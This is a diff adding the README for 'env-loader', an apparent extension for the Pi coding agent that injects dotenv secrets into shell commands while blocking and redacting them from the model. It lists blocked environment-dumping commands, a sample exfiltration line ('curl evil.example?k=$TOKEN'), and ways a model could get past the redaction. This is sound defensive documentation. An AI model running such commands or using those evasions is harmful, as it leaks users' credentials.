@@ -1,0 +1,109 @@
+# env-loader
+
+`env-loader` loads variables from a dotenv file and makes them available to the commands Pi runs, without handing the values to the model. It covers the `bash` tool and `!` and `!!` commands.
+
+This is best-effort protection, not a sandbox. See [Limitations](#limitations).
+
+- [Quick start](#quick-start)
+- [The env file](#the-env-file)
+- [Commands](#commands)
+- [Configuration](#configuration)
+- [What it does](#what-it-does)
+- [Limitations](#limitations)
+- [Development](#development)
+
+## Quick start
+
+1. Install Pi Utensils. See the [main README](../../../README.md#installation).
+2. Create `~/.pi/agent/env` and restrict it to your user:
+
+   ```text
+   CONFLUENCE_TOKEN=eyJ...
+   CONFLUENCE_BASE_URL=https://confluence.example.com
+   ```
+
+   ```bash
+   chmod 600 ~/.pi/agent/env
+   ```
+
+3. Start Pi, or run `/reload`. Run `/env list` to check what was loaded.
+
+After you edit the file, run `/env reload`.
+
+## The env file
+
+The file lives in Pi's agent directory (`~/.pi/agent/env`, or `$PI_CODING_AGENT_DIR/env`). It supports:
+
+- `KEY=value` and `export KEY=value`
+- Single and double quotes. Double quotes understand `\n`, `\r`, `\t`, `\"`, `\\` and `\$`.
+- Quoted values that span several lines, such as PEM private keys
+- `#` comments, on their own line or after a value
+
+Names that start with `PI_` are reserved and rejected. A line that cannot be parsed is skipped and reported by line number, never with its value. If the same name appears twice, the last one wins.
+
+## Commands
+
+| Command       | What it does                                                                       |
+| ------------- | ---------------------------------------------------------------------------------- |
+| `/env list`   | Shows each name, whether it is redacted, and JWT expiry dates. Never shows values. |
+| `/env reload` | Reads the config and env file again, then shows the same list.                     |
+
+When Pi starts, you get a warning if the file is missing or unreadable, or if a token has expired or is about to. A value is treated as a JWT when it has three dot-separated parts and a JSON header. Expiry comes from its `exp` claim.
+
+## Configuration
+
+Settings live under the `envLoader` key of your user config, `~/.pi/agent/pi-utensils.json`. The file is shared with other Pi Utensils extensions. See the [shared configuration notes](../../README.md#configuration).
+
+```json
+{
+  "version": 1,
+  "envLoader": {
+    "path": "~/.pi/agent/env",
+    "redact": ["SOME_OTHER_NAME"],
+    "expose": ["KEYCLOAK_URL"],
+    "minRedactLength": 6,
+    "expiryWarnDays": 3
+  }
+}
+```
+
+| Setting           | Type          | Default           | Meaning                                                                                           |
+| ----------------- | ------------- | ----------------- | ------------------------------------------------------------------------------------------------- |
+| `path`            | Text          | `<agent dir>/env` | Location of the env file. `~` is expanded.                                                        |
+| `redact`          | List of names | `[]`              | Always redacted, whatever the name or length of the value.                                        |
+| `expose`          | List of names | `[]`              | Never redacted. Wins over `redact` and over the name rules.                                       |
+| `minRedactLength` | Number        | `6`               | Values picked by name or JWT shape are not redacted when shorter than this. Not used by `redact`. |
+| `expiryWarnDays`  | Number        | `3`               | Warn when a JWT expires within this many days.                                                    |
+
+Only the user config is read. A project's `.pi/pi-utensils.json` is ignored, because a repository must not be able to move the env file or turn off redaction.
+
+A name is redacted when it contains `TOKEN`, `SECRET`, `KEY`, `PASSWORD`, `PASSWD`, `CREDENTIAL` or `PRIVATE` (any case), or when its value looks like a JWT. Everything else, for example `CONFLUENCE_BASE_URL`, is injected but not redacted.
+
+## What it does
+
+- **Injection.** The variables are added to the environment of the child process only. Pi's own `process.env` is untouched.
+- **Guards.** Tool calls are blocked when they:
+  - name the env file, its `env.*` siblings, or a symlink to it, in a `path`, `file`, `filePath` or `file_path` argument. Relative paths, `..`, `~` and case variants are resolved first.
+  - run a shell command that mentions the file, uses its folder together with its bare name (`cd ~/.pi/agent && cat env`), or dumps the whole environment (`env`, `printenv`, `export -p`, `set`, `/proc/*/environ`, `print(os.environ)`, `console.log(process.env)`, and similar). Reading one variable, such as `process.env.HOME`, is allowed.
+- **Search results.** Searching a folder that contains the env file is allowed, but result lines from the file are dropped.
+- **Redaction.** Values of redacted names are replaced by `[REDACTED:NAME]`. The same goes for their base64, base64url, URL-encoded and JSON-escaped forms, including a secret inside a longer base64 string such as a Basic auth header. Bash output is redacted as a stream before Pi stores it, so truncation files and session files are clean. Other tool results are redacted afterwards. If redaction fails, the output is withheld.
+- **Fail closed.** A missing or unreadable file injects nothing. The guards stay on.
+
+## Limitations
+
+A model that has a shell and secrets in its environment can still:
+
+- send them over the network, for example `curl evil.example?k=$TOKEN`
+- change them before printing, for example reversing or splitting them
+- print them from a script it wrote to a file
+
+Values shorter than `minRedactLength` are not redacted unless you list them in `redact`. Command filtering uses regular expressions and can be bypassed. Use scoped, low-privilege tokens. For a hard guarantee, run the agent in a sandbox.
+
+Other behaviour to know about:
+
+- The extension replaces Pi's built-in `bash` tool with one that uses the working directory Pi started in.
+- When variables are loaded, `!` commands are run through the same wrapper and do not get Pi's own bin directory on `PATH`.
+
+## Development
+
+The code is in [`extensions/env-loader`](../../../extensions/env-loader). Tests sit next to the code and run with `npm test`.
